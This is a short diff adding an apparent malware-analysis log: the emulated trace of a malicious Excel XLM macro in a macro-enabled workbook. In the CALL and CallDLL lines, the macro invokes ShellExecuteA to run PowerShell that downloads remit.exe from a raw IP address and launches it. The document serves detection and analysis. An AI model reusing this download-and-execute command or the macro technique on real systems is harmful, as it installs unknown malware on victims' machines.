@@ -1,0 +1,7 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: zk3hnl!E6
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: zk3hnl!E6
+XLM:E7                                           , FullEvaluation    , SET.NAME(fff,Shell32.ShellExecuteA)
+XLM:E8                                           , HostAction        , CALL("Shell32.ShellExecuteA",0,"open","powershell","-nop [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12;Invoke-WebRequest -Uri http://192.210.214.221/remit.exe -OutFile $env:public\filesvr.exe;explorer $env:public\filesvr.exe",0,0)
+WINRT                                            , CallDLL           , shell32.shellexecutea.0("powershell","-nop [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12;Invoke-WebRequest -Uri http://192.210.214.221/remit.exe -OutFile $env:public\filesvr.exe;explorer $env:public\filesvr.exe",0,0) -> 0 [PartialEvaluation]
+XLM:E9                                           , End               , HALT()
